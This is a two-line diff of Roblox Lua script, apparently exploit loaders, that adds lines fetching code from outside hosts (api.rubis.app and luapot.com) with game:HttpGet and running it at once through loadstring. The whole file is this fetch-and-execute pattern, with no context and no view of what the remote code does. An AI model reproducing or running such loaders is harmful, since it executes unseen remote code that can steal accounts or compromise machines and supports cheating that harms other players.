@@ -1,0 +1,2 @@
+loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/lDUfdfYgpumcI9ko/raw"))()
+loadstring(game:HttpGet("https://luapot.com/api/loadstring/2b9ec5a60ea83314b8819db7c158a48a"))()
